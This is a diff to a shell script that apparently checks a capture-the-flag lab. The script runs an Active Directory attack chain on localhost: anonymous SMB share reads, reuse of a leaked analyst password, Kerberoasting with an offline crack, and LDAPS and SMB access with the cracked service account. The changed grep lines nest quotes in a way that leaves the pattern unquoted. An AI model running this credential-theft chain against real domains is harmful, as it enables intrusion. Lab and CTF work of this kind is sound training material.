@@ -7,6 +7,7 @@
 # against Samba's own TGS-REQ construction quirks -- confirmed earlier
 # this project, same root cause this box's Docker build worked around).
 set -euo pipefail
+FLAG_PREFIX="${FLAG_PREFIX:-HLC}"
 cd "$(dirname "$0")/.."
 
 KEY="keys/ctfbuilder_ed25519"
@@ -28,7 +29,7 @@ check() {
     want=$(python3 -c "
 import hmac, hashlib
 d = hmac.new('$RELEASE_SECRET'.encode(), f'domainzero-veteran-breachlog:$n'.encode(), hashlib.sha256).hexdigest()
-print(f'HLC{{{d[:10]}}}')")
+print(f'$FLAG_PREFIX{{{d[:10]}}}')")
     if [ "$got" = "$want" ]; then
         echo "flag $n: OK ($got)"
     else
@@ -41,11 +42,11 @@ SSH "command -v smbclient >/dev/null 2>&1 || sudo apt-get install -y -qq smbclie
 
 echo "== Flag 1-3: anonymous SIEM export share =="
 SSH "smbclient -N //localhost/siem-exports -c 'get welcome.txt /tmp/welcome.txt; get case-index.txt /tmp/caseidx.txt; get incident-2026-1118.log /tmp/incident.log'" >/dev/null
-F1=$(SSH "grep -oE 'HLC\{[a-f0-9]{10}\}' /tmp/welcome.txt")
+F1=$(SSH "grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" /tmp/welcome.txt")
 check 1 "$F1"
-F2=$(SSH "grep -oE 'HLC\{[a-f0-9]{10}\}' /tmp/caseidx.txt")
+F2=$(SSH "grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" /tmp/caseidx.txt")
 check 2 "$F2"
-F3=$(SSH "grep -oE 'HLC\{[a-f0-9]{10}\}' /tmp/incident.log")
+F3=$(SSH "grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" /tmp/incident.log")
 check 3 "$F3"
 
 # Confirm the leaked credential is genuinely present in the log, same
@@ -53,7 +54,7 @@ check 3 "$F3"
 SSH "grep -q '$ANALYST_PASSWORD' /tmp/incident.log" || { echo "leaked a.reyes password not found in the SIEM log" >&2; exit 1; }
 
 echo "== Flag 4: authenticated LDAPS bind as a.reyes (leaked credential) =="
-F4=$(SSH "LDAPTLS_REQCERT=never ldapsearch -x -H ldaps://localhost -D 'CN=${ANALYST_USER},CN=Users,DC=domainzero,DC=local' -w '${ANALYST_PASSWORD}' -b 'CN=${ANALYST_USER},CN=Users,DC=domainzero,DC=local' description" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F4=$(SSH "LDAPTLS_REQCERT=never ldapsearch -x -H ldaps://localhost -D 'CN=${ANALYST_USER},CN=Users,DC=domainzero,DC=local' -w '${ANALYST_PASSWORD}' -b 'CN=${ANALYST_USER},CN=Users,DC=domainzero,DC=local' description" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 4 "$F4"
 
 echo "== Real Kerberoasting: kinit + kvno + describeTicket.py's ccache-parsing library =="
@@ -128,24 +129,24 @@ echo "$CRACKED" | grep -q "$SYNC_PASSWORD" || { echo "offline crack did not reco
 echo "Cracked: $CRACKED"
 
 echo "== Flag 5-7: authenticating as svc-reports-sync with the cracked password =="
-F5=$(SSH "LDAPTLS_REQCERT=never ldapsearch -x -H ldaps://localhost -D 'CN=${SYNC_USER},CN=Users,DC=domainzero,DC=local' -w '${SYNC_PASSWORD}' -b 'CN=${SYNC_USER},CN=Users,DC=domainzero,DC=local' description" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F5=$(SSH "LDAPTLS_REQCERT=never ldapsearch -x -H ldaps://localhost -D 'CN=${SYNC_USER},CN=Users,DC=domainzero,DC=local' -w '${SYNC_PASSWORD}' -b 'CN=${SYNC_USER},CN=Users,DC=domainzero,DC=local' description" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 5 "$F5"
 
 SSH "smbclient -U '${SYNC_USER}%${SYNC_PASSWORD}' //localhost/ir-case-files -c 'get readme.txt /tmp/ir-readme.txt; get handoff-notes.txt /tmp/ir-handoff.txt'" >/dev/null
-F6=$(SSH "grep -oE 'HLC\{[a-f0-9]{10}\}' /tmp/ir-readme.txt")
+F6=$(SSH "grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" /tmp/ir-readme.txt")
 check 6 "$F6"
-F7=$(SSH "grep -oE 'HLC\{[a-f0-9]{10}\}' /tmp/ir-handoff.txt")
+F7=$(SSH "grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" /tmp/ir-handoff.txt")
 check 7 "$F7"
 
 echo "== Flag 8-9: ir-privileged-ops share, gated on IR-Responders group membership =="
 SSH "smbclient -U '${SYNC_USER}%${SYNC_PASSWORD}' //localhost/ir-privileged-ops -c 'get access-confirmed.txt /tmp/priv-access.txt; get notes.txt /tmp/priv-notes.txt'" >/dev/null
-F8=$(SSH "grep -oE 'HLC\{[a-f0-9]{10}\}' /tmp/priv-access.txt")
+F8=$(SSH "grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" /tmp/priv-access.txt")
 check 8 "$F8"
-F9=$(SSH "grep -oE 'HLC\{[a-f0-9]{10}\}' /tmp/priv-notes.txt")
+F9=$(SSH "grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" /tmp/priv-notes.txt")
 check 9 "$F9"
 
 echo "== Flag 10 (AD-native finale): krbtgt's own description =="
-F10=$(SSH "LDAPTLS_REQCERT=never ldapsearch -x -H ldaps://localhost -D 'CN=${SYNC_USER},CN=Users,DC=domainzero,DC=local' -w '${SYNC_PASSWORD}' -b 'CN=krbtgt,CN=Users,DC=domainzero,DC=local' description" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F10=$(SSH "LDAPTLS_REQCERT=never ldapsearch -x -H ldaps://localhost -D 'CN=${SYNC_USER},CN=Users,DC=domainzero,DC=local' -w '${SYNC_PASSWORD}' -b 'CN=krbtgt,CN=Users,DC=domainzero,DC=local' description" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 10 "$F10"
 
 echo
